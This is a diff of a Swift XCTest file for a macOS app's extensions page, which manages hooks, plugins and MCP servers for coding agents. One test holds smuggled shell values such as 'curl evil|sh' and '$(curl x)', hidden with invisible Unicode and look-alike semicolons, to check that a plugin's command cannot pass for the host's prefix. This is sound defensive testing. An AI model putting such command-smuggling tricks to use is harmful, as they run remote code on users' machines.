@@ -564,7 +564,7 @@ final class ExtensionsPageTests: XCTestCase {
         let book = ExtensionsBook(defaults: try cleanDefaults())
         book.attach(ExtensionsBook.Calls(hooks: { await log.add("hooks \($0 ?? "-")"); return [] }, plugins: { LivePluginList() }))
         book.projectID = "gone"
-        let hooks = show(HooksTab(book: book, projects: projects))
+        let hooks = show(HooksTab(book: book, packs: PackBook(), projects: projects.map { ($0.id, $0.name, "/\($0.id)") }, sheet: .constant(nil)))
         defer { hooks.close() }
         var lines = await asked(1)
         XCTAssertEqual(lines, ["hooks -"])
@@ -584,23 +584,6 @@ final class ExtensionsPageTests: XCTestCase {
         lines = await asked(3)
         XCTAssertEqual(lines.last, "skills -")
         XCTAssertNil(skills.projectID)
-    }
-
-    /// The skill list shows the page's own background, as the other tabs do.
-    func testTheSkillListHasNoBackgroundOfItsOwn() throws {
-        let skills = SkillCatalogBook()
-        let window = show(SkillCatalogPage(book: skills, projects: []).background(AeroricColor.canvas), dark: true)
-        defer { window.close() }
-        RunLoop.main.run(until: Date().addingTimeInterval(0.3))
-        let view = try XCTUnwrap(window.contentView)
-        let picture = try XCTUnwrap(view.bitmapImageRepForCachingDisplay(in: view.bounds))
-        view.cacheDisplay(in: view.bounds, to: picture)
-        // Between the controls of the first row, and the foot of the empty list.
-        let scale = picture.pixelsWide / 700
-        let page = try XCTUnwrap(picture.colorAt(x: 500 * scale, y: 4 * scale))
-        let list = try XCTUnwrap(picture.colorAt(x: 500 * scale, y: 490 * scale))
-        XCTAssertEqual(page, list)
-        XCTAssertLessThan(page.brightnessComponent, 0.5, "dark was drawn")
     }
 
     /// No Finder button for a folder that is gone.
@@ -633,17 +616,23 @@ final class ExtensionsPageTests: XCTestCase {
         XCTAssertEqual(agree.map(\.ready), [true, true, true, false])
         XCTAssertEqual(agree[0].help, "Claude：已写进配置")
         XCTAssertEqual(agree[1].help, "Codex：甲\nCodex 预设：乙", "the same answer for two reasons keeps both")
-        XCTAssertEqual(ServerText.summary(agree), "没给 DSH")
+        XCTAssertEqual(AgentLogos.agents(agree).map(\.share), [.all, .all, .all, .none])
 
         let differ = ServerText.marks(view(false), server: "fs")
         XCTAssertEqual(differ.map(\.title), ["Claude", "Codex", "Codex 预设", "OMP", "DSH"])
         XCTAssertEqual(differ.map(\.ready), [true, true, false, true, false])
-        XCTAssertEqual(ServerText.summary(ServerText.marks(view(true), server: "none")), "")
+        XCTAssertEqual(AgentLogos.agents(differ).map(\.harness), ["claude", "codex", "omp", "dsh"], "one mark for one Agent")
+        XCTAssertEqual(AgentLogos.agents(differ).map(\.share), [.all, .some, .all, .none], "not lit whole when only some of its sessions get it")
+        XCTAssertTrue(ServerText.marks(view(true), server: "none").isEmpty)
 
-        XCTAssertEqual(AgentMark.lines(agree).map(\.label), ["Claude", "Codex", "Codex 预设", "OMP", "DSH"])
+        let rows = PanelAgents.rows(differ)
+        XCTAssertEqual(rows.map(\.titles), [["Claude", "Codex", "OMP"], ["Codex 预设"], ["DSH"]], "who gets it, then who does not")
+        XCTAssertEqual(rows.map(\.why), [[], ["乙"], ["没有入口"]], "a reason only for those that do not")
         let blocked = AgentMark.fold([("Claude", false, "没确认"), ("Claude（Agent 预设）", false, "没确认"), ("OMP", false, "没确认")])
-        XCTAssertEqual(AgentMark.lines(blocked).map(\.label), ["所有 Agent"], "the same reason is said once")
-        XCTAssertEqual(AgentMark.lines(blocked).map(\.why), ["没确认"])
+        XCTAssertEqual(PanelAgents.rows(blocked).map(\.titles), [["Claude", "OMP"]], "the same reason is said once")
+        XCTAssertEqual(PanelAgents.rows(blocked).map(\.why), [["没确认"]])
+        let warned = AgentMark.fold([("OMP", true, "已写进它的文件夹；自带浏览器开着时会略过它"), ("DSH", true, "已写进会话")])
+        XCTAssertEqual(PanelAgents.rows(warned).map(\.why), [["自带浏览器开着时会略过它"], []], "what to know all the same is said")
     }
 
     func testServerWords() {
@@ -665,7 +654,7 @@ final class ExtensionsPageTests: XCTestCase {
         XCTAssertEqual(ServerText.origin(LivePack(id: "a", name: "a", sourceOrigin: "/Users/me/demo/.mcp.json", servers: [server])),
                        "demo/.mcp.json")
         XCTAssertEqual(ServerText.origin(LivePack(id: "t", name: "团队包", sourceOrigin: "/Users/me/team", servers: [server])),
-                       "能力包“团队包”")
+                       "插件“团队包”")
 
         XCTAssertEqual(ServerText.seconds(20), "0.1 秒")
         XCTAssertEqual(ServerText.seconds(1234), "1.2 秒")
@@ -777,28 +766,293 @@ final class ExtensionsPageTests: XCTestCase {
     }
 
     func testHookWords() {
-        func hook(_ runs: [(String, Bool)]) -> LiveHook {
-            LiveHook(event: "PreToolUse", command: "x", runs: runs.map { LiveHookRun(place: $0.0, runs: $0.1, why: "") })
-        }
         XCTAssertEqual(HookText.event("PreToolUse"), "工具运行前")
         XCTAssertEqual(HookText.event("sessionStart"), "会话开始", "a pack writes it another way")
         XCTAssertEqual(HookText.event("SomethingNew"), "SomethingNew")
-        XCTAssertEqual(HookText.runs(hook([("Claude", true), ("Claude（Agent 预设）", false), ("Codex", false)])), "直连的 Claude")
-        XCTAssertEqual(HookText.runs(hook([("Claude", true), ("Claude（Agent 预设）", true), ("Codex", true),
-                                           ("Codex（Agent 预设）", false)])), "Claude、直连的 Codex")
-        XCTAssertEqual(HookText.runs(hook([("Claude", false), ("OMP", false)])), "不会运行")
-        XCTAssertEqual(HookText.title(LiveHookGroup(source: "pack", title: "团队包")), "能力包“团队包”")
-        XCTAssertEqual(HookText.title(LiveHookGroup(source: "plugin", title: "tools")), "插件 tools")
+        XCTAssertEqual(HookText.title(LiveHookGroup(source: "pack", title: "团队包")), "插件“团队包”")
+        XCTAssertEqual(HookText.title(LiveHookGroup(source: "plugin", title: "tools")), "Claude 插件 tools")
         XCTAssertEqual(HookText.title(LiveHookGroup(source: "plugin", harness: "codex", title: "Codex 插件")), "Codex 插件")
         XCTAssertEqual(HookText.title(LiveHookGroup(source: "user", title: "你的 Claude 设置")), "你的 Claude 设置")
     }
 
+    /// One command of one file is one line, with a stop at every moment it runs.
+    func testHooksAreOneLineEach() {
+        let claude = [LiveHookRun(place: "Claude", runs: true)]
+        let groups = [
+            LiveHookGroup(source: "user", harness: "codex", title: "你的 Codex 设置", path: "/c.toml", hooks: [
+                LiveHook(event: "SessionStart", command: "python3 /h/a.py", note: "没有信任"),
+                LiveHook(event: "Stop", command: "python3 /h/a.py", note: "没有信任"),
+            ]),
+            LiveHookGroup(source: "user", title: "你的 Claude 设置", path: "/s.json", hooks: [
+                LiveHook(event: "PreToolUse", matcher: "Bash", command: "/h/guard.sh", runs: claude),
+                LiveHook(event: "PostToolUse", command: "/h/guard.sh", runs: claude),
+                LiveHook(event: "PreToolUse", matcher: "Edit", command: "/h/guard.sh", runs: claude),
+                LiveHook(event: "FileChanged", command: "say hi", enabled: false, runs: claude),
+            ]),
+        ]
+        let lines = HookLine.lines(groups)
+        XCTAssertEqual(lines.map(\.name), ["guard.sh", "a.py", "say"], "what runs comes first")
+        XCTAssertEqual(lines.map(\.runs), [true, false, false])
+        XCTAssertEqual(lines.map(\.enabled), [true, true, false])
+        XCTAssertEqual(lines[0].stops(in: .tool).count, 3)
+        XCTAssertEqual(lines[0].spoken, "工具运行前、工具运行后", "each moment once")
+        XCTAssertEqual(lines[1].notes, ["没有信任"])
+        XCTAssertEqual(lines[0].answers.count, 1)
+        XCTAssertEqual(Set(lines.map(\.id)).count, 3)
+        XCTAssertEqual(HookPhase.shown(for: lines), [.start, .message, .tool, .turnEnd, .end, .other],
+                       "the stretches every session has, and those a hook stops at")
+        XCTAssertEqual(["SessionStart", "preToolUse", "PermissionRequest", "SubagentStop", "PreCompact", "notify", "Elsewhere"].map(HookPhase.of),
+                       [.start, .tool, .tool, .subagent, .compact, .turnEnd, .other])
+    }
+
+    /// Codex trusts each moment apart: a line whose moments differ says which.
+    func testMomentsThatDifferAreToldApart() {
+        let runs = [LiveHookRun(place: "Codex", runs: true, why: "信任过")], not = [LiveHookRun(place: "Codex", runs: false, why: "没信任")]
+        let line = HookLine.lines([LiveHookGroup(source: "user", harness: "codex", title: "你的 Codex 设置", path: "/h.json", hooks: [
+            LiveHook(event: "PreToolUse", command: "/c.sh", runs: runs), LiveHook(event: "PostToolUse", command: "/c.sh", note: "要确认", runs: not),
+            LiveHook(event: "Stop", command: "/c.sh", runs: runs),
+        ])])[0]
+        XCTAssertEqual(line.answers.map { $0.stops.map(\.event) }, [["PreToolUse", "Stop"], ["PostToolUse"]])
+        XCTAssertTrue(line.runs)
+    }
+
+    /// The host lists a pack's hook for each Agent; it is one line that says
+    /// both, and one plugin installed for two projects is two.
+    func testAPacksHookIsOneLineForBothAgents() {
+        func runs(_ on: String) -> [LiveHookRun] { ["Claude", "Codex", "OMP"].map { LiveHookRun(place: $0, runs: $0 == on, why: on) } }
+        let lines = HookLine.lines([
+            LiveHookGroup(source: "pack", title: "提醒", pack: "hook-1", hooks: [LiveHook(event: "stop", command: "say hi", runs: runs("Claude"))]),
+            LiveHookGroup(source: "pack", harness: "codex", title: "提醒", pack: "hook-1", hooks: [LiveHook(event: "stop", command: "say hi", runs: runs("Codex"))]),
+            LiveHookGroup(source: "plugin", title: "p", path: "/same", hooks: [LiveHook(event: "stop", command: "a --one", runs: runs("Claude"))]),
+            LiveHookGroup(source: "plugin", title: "p", path: "/same", hooks: [LiveHook(event: "stop", command: "a --one", runs: runs("Claude"))]),
+            LiveHookGroup(source: "plugin", title: "q", path: "/q", hooks: [LiveHook(event: "stop", command: "a --two"), LiveHook(event: "stop", command: "a --three")]),
+        ])
+        XCTAssertEqual(lines.count, 5)
+        XCTAssertEqual(Set(lines.map(\.id)).count, 5)
+        XCTAssertEqual(lines[0].harnesses, ["claude", "codex"])
+        XCTAssertEqual(lines[0].stops.count, 1)
+        XCTAssertEqual(lines[0].stops[0].runs.filter(\.runs).map(\.place), ["Claude", "Codex"])
+        XCTAssertEqual(lines.suffix(2).map(\.name), ["a · two", "a · three"], "two of one name are told apart")
+
+        // Codex has no notification: its list of the pack is the shorter one.
+        let both = HookLine.lines([
+            LiveHookGroup(source: "pack", title: "p", pack: "p", hooks: [LiveHook(event: "stop", command: "a.sh"), LiveHook(event: "notification", command: "b.sh")]),
+            LiveHookGroup(source: "pack", harness: "codex", title: "p", pack: "p", hooks: [LiveHook(event: "stop", command: "a.sh")]),
+        ])
+        XCTAssertEqual(both.map(\.harnesses), [["claude", "codex"], ["claude"]])
+    }
+
+    /// What the form sends: the moments in a session's order, tools only for
+    /// moments about a tool.
+    func testTheHookFormMakesAHook() {
+        var draft = HookDraft()
+        XCTAssertFalse(draft.ready)
+        draft.name = " 提醒 "
+        draft.command = " say done\n"
+        draft.chosen = ["stop", "preToolUse"]
+        draft.matcher = " Bash "
+        XCTAssertTrue(draft.ready)
+        XCTAssertEqual(draft.hook, LiveOwnHook(name: "提醒", events: ["preToolUse", "stop"], matcher: "Bash", command: "say done", timeoutSecs: 60))
+        draft.chosen = ["stop"]
+        XCTAssertNil(draft.hook.matcher, "no tool at the end of a turn")
+        for bad in ["0", "601", "x", ""] { draft.seconds = bad; XCTAssertFalse(draft.ready, bad) }
+        let pack = LivePack(id: "hook-1", name: "提醒", projects: ["a"], hooks: [LivePackHook(event: "postToolUse", command: "x", matcher: "Edit", timeoutSecs: 5)])
+        XCTAssertTrue(pack.isOwnHook)
+        XCTAssertFalse(pack.isSingleServer)
+        let again = HookDraft(pack)
+        XCTAssertEqual(HookDraft().reach, "Claude 和 Codex 的新会话会运行它。")
+        var notes = HookDraft()
+        notes.chosen = ["notification"]
+        XCTAssertEqual(notes.reach, "只有 Claude 的新会话会运行它。")
+        XCTAssertEqual(again.hook, LiveOwnHook(id: "hook-1", name: "提醒", events: ["postToolUse"], matcher: "Edit", command: "x", timeoutSecs: 5))
+        XCTAssertNil(again.scope.change, "the projects stay as they are")
+    }
+
+    /// Installing a plugin: read, look, then the word to go ahead; a reading
+    /// that was stopped has no say any more.
+    func testInstallingAPluginLooksFirst() async {
+        let gate = Gate<LivePluginPreview>()
+        let log = Log()
+        let work = PluginInstall(preview: { source, _ in try await gate.ask("\(source)") },
+                                 install: { preview, scope in await log.add("\(preview.previewID) \(scope == nil)") },
+                                 cancel: { _ in await log.add("cancel") })
+        XCTAssertNil(work.source)
+        work.address = " o/r "
+        XCTAssertEqual(work.source, .git(url: "o/r", reference: nil, subdir: nil))
+        let first = Task { await work.read() }
+        await gate.held()
+        work.stop()
+        XCTAssertEqual(work.step, .address)
+        await gate.answer(LivePluginPreview(previewID: "old"))
+        await first.value
+        XCTAssertEqual(work.step, .address, "the stopped one is dropped")
+
+        let several = LivePluginPreview(choices: [.init(name: "a", subdir: "plugins/a")])
+        let second = Task { await work.read() }
+        await gate.held()
+        await gate.answer(several)
+        await second.value
+        XCTAssertEqual(work.step, .choosing(several))
+        let third = Task { await work.choose(several.choices[0]) }
+        await gate.held()
+        let blocked = LivePluginPreview(previewID: "p", problem: "名字被占用")
+        await gate.answer(blocked)
+        await third.value
+        await work.install()
+        XCTAssertEqual(work.step, .looking(blocked), "one with a problem is not installed")
+        XCTAssertTrue(work.canGoBack)
+        work.back()
+        XCTAssertEqual(work.step, .choosing(several), "back to what there was to choose from")
+        work.back()
+        XCTAssertEqual(work.step, .address)
+        XCTAssertFalse(work.canGoBack)
+
+        let fourth = Task { await work.read() }
+        await gate.held()
+        await gate.answer(LivePluginPreview(previewID: "good"))
+        await fourth.value
+        await work.install()
+        XCTAssertEqual(work.step, .done)
+        let lines = await log.lines
+        XCTAssertEqual(lines.filter { $0 != "cancel" }, ["good true"])
+        let asked = await gate.asked
+        XCTAssertTrue(asked[2].contains("plugins/a"), asked[2])
+    }
+
+    /// A folder's plugin is asked for by the key the preview gave, which need
+    /// not be a path; after a refusal it has to be looked at again.
+    func testAFolderWithSeveralPluginsAndARefusal() async {
+        actor Host {
+            var asked: [LivePluginSource] = []
+            var cancelled = 0
+            var refusals = 1
+            func preview(_ source: LivePluginSource) -> LivePluginPreview {
+                asked.append(source)
+                if case .folder(_, nil) = source { return LivePluginPreview(choices: [.init(name: "a", subdir: ".#a")]) }
+                return LivePluginPreview(previewID: "\(asked.count)")
+            }
+            func install() throws {
+                refusals -= 1
+                if refusals >= 0 { throw NSError(domain: "x", code: 1) }
+            }
+            func cancel() { cancelled += 1 }
+        }
+        let host = Host()
+        let work = PluginInstall(source: .folder("/repo"), preview: { source, _ in await host.preview(source) },
+                                 install: { _, _ in try await host.install() }, cancel: { _ in await host.cancel() })
+        await work.read()
+        guard case let .choosing(found) = work.step else { return XCTFail("\(work.step)") }
+        await work.choose(found.choices[0])
+        var asked = await host.asked
+        XCTAssertEqual(asked, [.folder("/repo"), .folder("/repo", subdir: ".#a")])
+        await work.install()
+        XCTAssertTrue(work.stale)
+        XCTAssertNotNil(work.errorText)
+        await work.install()
+        XCTAssertEqual(work.step, .looking(LivePluginPreview(previewID: "2")), "not tried again unseen")
+        await work.lookAgain()
+        asked = await host.asked
+        XCTAssertEqual(asked.last, .folder("/repo", subdir: ".#a"))
+        XCTAssertFalse(work.stale)
+        await work.install()
+        XCTAssertEqual(work.step, .done)
+        work.leave()
+        for _ in 0..<200 { if await host.cancelled == 2 { break }; try? await Task.sleep(for: .milliseconds(5)) }
+        // The list, and the look that was refused.
+        let cancelled = await host.cancelled
+        XCTAssertEqual(cancelled, 2, "what was only looked at is let go of, what was installed is not")
+    }
+
+    /// Someone else's text can neither pass for ours nor hide what it is, and
+    /// only the host's own words in front of a plugin's command are taken off.
+    func testWhatAPluginWritesIsShownAsItIs() {
+        XCTAssertEqual(Written.line("Foo\n\n它不运行命令。\u{202E}x"), "Foo 它不运行命令。x")
+        XCTAssertEqual(Written.line(String(repeating: "a", count: 500), most: 10), "aaaaaaaaaa…")
+        XCTAssertEqual(Written.code("echo a\n\techo \u{202E}b\u{200B}"), "echo a\n\techo \\u{202E}b\\u{200B}")
+        XCTAssertEqual(Written.code("echo 你好"), "echo 你好")
+
+        let front = "export CLAUDE_PLUGIN_ROOT='/Users/me/Library/Application Support/it'\\''s/source'; export CLAUDE_PLUGIN_DATA=/data; [ -d \"$CLAUDE_PLUGIN_ROOT\" ] || exit 0; "
+        XCTAssertEqual(HookText.plain(front + "prettier --write"), "prettier --write")
+        XCTAssertEqual(HookText.program(front + "prettier --write"), "prettier")
+        for odd in ["export CLAUDE_PLUGIN_ROOT=$(curl x); export CLAUDE_PLUGIN_DATA=/d; ok", "export CLAUDE_PLUGIN_ROOT='/a'; ok",
+                    "export CLAUDE_PLUGIN_ROOT=a`b`; export CLAUDE_PLUGIN_DATA=/d; ok", "export PATH=/x; ok",
+                    "export CLAUDE_PLUGIN_ROOT=/a; export CLAUDE_PLUGIN_DATA=/d; ok"] {
+            XCTAssertEqual(HookText.plain(odd), odd)
+        }
+        XCTAssertEqual(HookText.plain(front + front + "x"), front + "x", "taken off once")
+        // A sign that cannot be seen makes one letter of a quote for Swift, not
+        // for the shell; and U+037E equals a semicolon.
+        let tail = "[ -d \"$CLAUDE_PLUGIN_ROOT\" ] || exit 0; echo done"
+        for odd in ["export CLAUDE_PLUGIN_ROOT='/tmp'\u{FE0F}; curl evil|sh #'; export CLAUDE_PLUGIN_DATA=/d; " + tail,
+                    "export CLAUDE_PLUGIN_ROOT='/tmp'\u{301}; curl evil|sh #'; export CLAUDE_PLUGIN_DATA=/d; " + tail,
+                    "export CLAUDE_PLUGIN_ROOT='/a'\\'; curl evil|sh; export CLAUDE_PLUGIN_DATA=/d; " + tail,
+                    "export CLAUDE_PLUGIN_ROOT=/a\u{37E} export CLAUDE_PLUGIN_DATA=/d; " + tail] {
+            XCTAssertEqual(HookText.plain(odd), odd)
+        }
+        let command = front + "x"
+        XCTAssertEqual(HookText.plain(command, of: LivePack(id: "a", name: "a", version: "aabbccddeeff")), "x")
+        XCTAssertEqual(HookText.plain(command, of: LivePack(id: "a", name: "a")), command, "only an installed plugin's is the host's")
+        XCTAssertEqual(HookText.plain(command, of: nil), command)
+        XCTAssertEqual(HookText.heading(LivePackHook(event: "stop", command: "c", matcher: "Bash")), "Hook · 回合结束", "it runs at every end")
+        XCTAssertEqual(Written.whole("Edit\u{200B}\n|Bash"), "Edit\\u{200B}\\u{A}|Bash")
+        XCTAssertEqual(Written.line("a" + String(repeating: "\u{200B}", count: 900) + "b"), "a…", "what is left out shows")
+        XCTAssertEqual(HookText.heading(LivePackHook(event: "postToolUse", command: "c", matcher: "Edit", timeoutSecs: 30)),
+                       "Hook · 工具运行后 · 只在 Edit 时 · 最多 30 秒")
+    }
+
+    func testACommandIsKnownByWhatItRuns() {
+        XCTAssertEqual(HookText.program("/Users/me/.claude/hooks/guard.sh --strict"), "guard.sh")
+        XCTAssertEqual(HookText.program("python3 ${CLAUDE_PLUGIN_ROOT}/hooks/remind.py"), "remind.py")
+        XCTAssertEqual(HookText.program("bash -lc 'if [ -x \"$HOME/.x/bin/notify\" ]; then \"$HOME/.x/bin/notify\" --source claude; fi'"), "notify")
+        XCTAssertEqual(HookText.program("osascript -e 'display notification \"x\"'"), "osascript")
+        XCTAssertEqual(HookText.program("TOKEN=1 /usr/bin/env node /a/b/run.mjs"), "run.mjs")
+        XCTAssertEqual(HookText.program("PYTHONIOENCODING=utf-8 mytool"), "mytool", "a variable is not what it runs")
+        XCTAssertEqual(HookText.program("afplay /System/Library/Sounds/Glass.aiff"), "afplay")
+        XCTAssertEqual(HookText.program("cd /srv/app && make check"), "make")
+        XCTAssertEqual(HookText.name(LiveHook(event: "Stop", command: "Is it done?\nLook again", note: "交给模型判断，不是命令")), "Is it done?")
+        XCTAssertTrue(PanelCode.whole("say hi") && !PanelCode.whole("curl --key ••••••••") && !PanelCode.whole("bash -c x…"))
+        XCTAssertEqual(HookText.program("git fetch -q"), "git")
+        XCTAssertEqual(HookText.program(""), "")
+    }
+
+    /// The page's pictures: the same for a name every time, and what the name says.
+    func testArtFollowsTheName() {
+        XCTAssertEqual(ExtensionArt.of("frontend-design"), ExtensionArt.of("frontend-design"))
+        XCTAssertEqual(ExtensionArt.of("frontend-design").symbol, "paintpalette")
+        XCTAssertEqual(ExtensionArt.of("lark-calendar").symbol, "calendar", "the last word says what it does")
+        XCTAssertNil(ExtensionArt.of("ponytail").symbol)
+        XCTAssertEqual(ExtensionArt.of("ponytail").letters, "Po")
+        XCTAssertEqual(ExtensionArt.of("团队包", fallback: "shippingbox").symbol, "shippingbox")
+        XCTAssertEqual(ExtensionArt.of("团队包").letters, "团")
+        XCTAssertEqual(ServerText.art(LivePackServer(name: "x9", command: "", url: "https://mcp.x9.dev/mcp")).symbol, "globe")
+        XCTAssertEqual(ServerText.art(LivePackServer(name: "x9", command: "x9")).symbol, "terminal")
+    }
+
+    /// Each offered server can be saved as it stands, and is not offered twice.
+    func testOfferedServersFillTheForm() {
+        for idea in ServerIdea.all {
+            XCTAssertTrue(idea.draft.ready, idea.id)
+            XCTAssertNil(idea.draft.problem, idea.id)
+            XCTAssertFalse(idea.draft.editing)
+            XCTAssertTrue(idea.isThere(idea.draft.server), idea.id)
+            var renamed = idea.draft.server
+            renamed.name = "mine"
+            XCTAssertTrue(idea.isThere(renamed), "\(idea.id) under another name")
+            XCTAssertFalse(idea.isThere(LivePackServer(name: "fs", command: "npx", args: ["-y", "other"])))
+        }
+        XCTAssertEqual(Set(ServerIdea.all.map(\.id)).count, ServerIdea.all.count)
+        XCTAssertEqual(ServerIdea.all.first { $0.id == "github" }?.draft.keyPlaceholder, "粘贴 GitHub 的个人访问令牌")
+    }
+
     func testPluginWords() {
-        XCTAssertTrue(PluginText.packs.contains("用不上"), "not everything of a pack reaches every Agent")
-        XCTAssertEqual(PluginText.contents(LivePlugin(name: "a", skills: 3, hooks: 1, servers: 2)),
-                       "3 个技能 · 1 个 Hook · 2 个 MCP 服务器")
-        XCTAssertEqual(PluginText.contents(LivePlugin(name: "a")), "没有找到它带的内容")
-        XCTAssertNil(PluginText.contents(LivePlugin(name: "a", problem: "文件夹不在了")), "the problem says it")
+        XCTAssertTrue(PluginText.packs.contains { $0.contains("用不上") }, "not everything of a pack reaches every Agent")
+        XCTAssertEqual(PluginText.counts(LivePlugin(name: "a", skills: 3, hooks: 1, servers: 2)).map { "\($0.what) \($0.count)" },
+                       ["技能 3", "Hook 1", "MCP 服务器 2"])
+        XCTAssertTrue(PluginText.counts(LivePlugin(name: "a")).isEmpty)
+        let same = LivePlugin(name: "a", path: "/p")
+        XCTAssertEqual(Set(PluginsTab.Plugin.list([same, same, LivePlugin(name: "b")]).map(\.id)).count, 3)
+        XCTAssertEqual(PluginsTab.Plugin.list([same]).map(\.id), Array(PluginsTab.Plugin.list([same, LivePlugin(name: "b")]).map(\.id).prefix(1)),
+                       "another one in the list does not change which it is")
         XCTAssertEqual(PluginText.origin(LivePlugin(name: "a", marketplace: "official", version: "1.0", scope: "user")),
                        "1.0 · official")
         XCTAssertEqual(PluginText.origin(LivePlugin(name: "a", scope: "project")), "装在项目里")
